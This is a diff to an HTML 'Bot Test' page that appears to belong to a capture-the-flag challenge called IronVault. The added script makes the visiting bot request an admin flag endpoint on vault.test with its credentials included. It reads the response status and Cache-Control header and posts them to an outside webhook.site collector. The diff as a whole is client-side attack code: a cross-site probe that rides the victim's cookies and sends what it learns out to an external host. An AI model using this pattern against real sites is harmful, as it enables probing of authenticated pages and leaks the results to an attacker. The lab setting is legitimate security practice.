@@ -6,13 +6,53 @@
   <title>Bot Test</title>
 </head>
 <body>
-  <h1>IronVault Bot Test</h1>
-  <p>Bot successfully visited this page.</p>
+  <h2>IronVault Bot Test</h2>
+  <pre id="result">Testing...</pre>
 
   <script>
-    document.title = "DONE";
+    const WEBHOOK =
+      "https://webhook.site/a01b82f3-839b-479e-96db-6655157935bb";
 
-    console.log("Bot visited the page");
+    async function report(message) {
+      try {
+        await fetch(WEBHOOK, {
+          method: "POST",
+          mode: "no-cors",
+          body: message
+        });
+      } catch (e) {
+        console.error(e);
+      }
+    }
+
+    async function run() {
+      document.title = "RUNNING";
+
+      const result = document.getElementById("result");
+
+      try {
+        const response = await fetch(
+          "http://vault.test:8890/admin/flag?prefix=",
+          { credentials: "include" }
+        );
+
+        const cache = response.headers.get("Cache-Control");
+
+        const message =
+          "status=" + response.status +
+          ", cache=" + cache;
+
+        result.textContent = message;
+        await report(message);
+      } catch (e) {
+        result.textContent = String(e);
+        await report("ERROR: " + String(e));
+      }
+
+      document.title = "DONE";
+    }
+
+    run();
   </script>
 </body>
 </html>
